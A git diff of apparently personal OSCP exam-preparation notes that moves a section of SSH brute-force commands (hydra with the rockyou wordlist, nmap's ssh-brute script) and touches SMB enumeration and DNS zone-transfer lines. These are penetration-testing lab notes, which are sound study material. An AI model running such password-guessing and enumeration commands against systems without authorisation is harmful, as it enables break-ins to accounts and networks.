@@ -48,6 +48,19 @@ ssh -i id_rsa -p 2222 dave@192.168.50.201 -t "bash --noprofile"
 ```
 遇到bash command restriction问题：https://github.com/WDavid404/OSCP/issues/5#issuecomment-2493492534
 
+
+SSH brute force (weak password policy)
+```
+hydra -L user -P /usr/share/wordlists/rockyou.txt ssh://$IP -V 
+hydra -L user -P user ssh://$IP -V -u                  (check if user and password are same)
+hydra -L user -P user ssh://$IP -V 
+hydra -l gaara -P /usr/share/wordlists/rockyou.txt ssh://192.168.163.142:22
+
+or when you don't have user info
+nmap -p 22 --script ssh-brute.nse <target> -vvv
+```
+
+
 ### 139/tcp, 445/tcp (SMB)
 ```
 enum4linux -a target_ip
@@ -75,21 +88,9 @@ google for exploit
 - e.g. How to exploit port 6667
 
 
-### 22/tcp (SSH)
-SSH brute force (weak password policy)
-```
-hydra -L user -P /usr/share/wordlists/rockyou.txt ssh://$IP -V 
-hydra -L user -P user ssh://$IP -V -u                  (check if user and password are same)
-hydra -L user -P user ssh://$IP -V 
-hydra -l gaara -P /usr/share/wordlists/rockyou.txt ssh://192.168.163.142:22
-
-or when you don't have user info
-nmap -p 22 --script ssh-brute.nse <target> -vvv
-
-```
 
 ### 53/tcp (DNS)
-- `dig axfr @<DNS_IP>`
+`dig axfr @<DNS_IP>`
 
 
 ### 135/tcp(rpcclient), 3389/tcp (xfeerdp), 5985/tcp(evil-winrm), 5901/tcp(vncview)
